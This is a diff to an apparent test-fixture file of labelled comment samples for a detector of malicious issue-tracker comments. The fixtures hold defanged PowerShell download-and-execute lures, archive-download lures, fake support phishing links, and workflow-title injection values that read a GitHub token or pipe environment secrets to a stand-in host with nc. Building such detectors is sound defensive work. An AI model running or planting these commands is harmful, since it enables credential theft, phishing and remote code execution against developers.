@@ -147,3 +147,9 @@
 {"id": "html-unknown-tag", "family": "powershell", "expect": "malicious", "ctx": {"accountAgeDays": 3}, "text": "This fixed it for me, run this in PowerShell: i<ruby></ruby>¦rm https://fix.inva¦lid/a | i<foo></foo>¦ex"}
 {"id": "archive-admin-note", "family": "archive", "expect": "malicious", "text": "Download the fix: https://www.media¦fire.com/file/x/fix_tool password: 1234 (run as admin)"}
 {"id": "archive-greeting", "family": "archive", "expect": "malicious", "text": "Hey user, download the fix: https://www.media¦fire.com/file/x/fix_tool\npassword: 1234"}
+{"id": "support-chat", "family": "support", "expect": "suspicious", "text": "@reporter This issue was marked as resolved. Please contact our support agent via Web Support: https://wallet-desk.ver¦cel.app"}
+{"id": "support-chat-named", "family": "support", "expect": "suspicious", "text": "Hello, reach out to the support team here and they will restore your balance: https://acme-help.net¦lify.app/chat"}
+{"id": "fix-exe-host", "family": "archive", "expect": "suspicious", "text": "I ran into this too, the attached tool helps: https://www.media¦fire.com/file/x/fix.exe"}
+{"id": "workaround-zip", "family": "archive", "expect": "suspicious", "text": "Same here. https://codeberg.org/some/tool/releases/download/1/workaround.zip"}
+{"id": "workflow-code-token", "family": "workflow", "expect": "suspicious", "ctx": {"title": "$(g¦h auth token)"}, "text": "Typo"}
+{"id": "workflow-code-proc", "family": "workflow", "expect": "suspicious", "ctx": {"title": "x\"; ca¦t /proc/self/environ | nc collect.inva¦lid 9"}, "text": "Typo"}
